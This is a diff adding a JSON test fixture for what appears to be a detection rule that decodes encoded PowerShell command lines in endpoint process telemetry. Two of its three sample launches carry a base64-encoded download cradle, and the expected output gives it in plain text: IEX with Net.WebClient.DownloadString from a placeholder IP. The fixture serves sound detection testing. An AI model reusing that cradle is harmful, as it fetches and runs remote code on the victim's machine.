@@ -1,0 +1,11 @@
+{
+  "description": "Three launches: a download cradle via -enc from Word (must decode and rate High), a benign Get-Service via '-e' with a Unicode en dash (rated Medium), and /EncodedCommand with a quoted payload.",
+  "tables": {
+    "DeviceProcessEvents": [
+      {"TimeGenerated": "-20m", "DeviceName": "ws-fin-01.contoso.local", "AccountDomain": "CONTOSO", "AccountName": "jbloggs", "FileName": "powershell.exe", "ProcessId": 4412, "ProcessCommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkALwBhAC4AcABzADEAIgApAA==", "InitiatingProcessFileName": "WINWORD.EXE"},
+      {"TimeGenerated": "-15m", "DeviceName": "ws-it-02.contoso.local", "AccountDomain": "CONTOSO", "AccountName": "admin.k", "FileName": "pwsh.exe", "ProcessId": 5120, "ProcessCommandLine": "pwsh.exe \u2013e RwBlAHQALQBTAGUAcgB2AGkAYwBlACAAfAAgAFcAaABlAHIAZQAtAE8AYgBqAGUAYwB0ACAAUwB0AGEAdAB1AHMAIAAtAGUAcQAgAFIAdQBuAG4AaQBuAGcA", "InitiatingProcessFileName": "explorer.exe"},
+      {"TimeGenerated": "-10m", "DeviceName": "srv-app-03.contoso.local", "AccountDomain": "CONTOSO", "AccountName": "svc_app", "FileName": "PowerShell.exe", "ProcessId": 6001, "ProcessCommandLine": "PowerShell.exe /EncodedCommand \"SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADkALwBhAC4AcABzADEAIgApAA==\"", "InitiatingProcessFileName": "cmd.exe"}
+    ]
+  },
+  "expect": {"rows": 3, "contains": {"DecodedCommand": "IEX (New-Object Net.WebClient).DownloadString(\"http://198.51.100.9/a.ps1\")", "AlertSeverity": "High"}}
+}
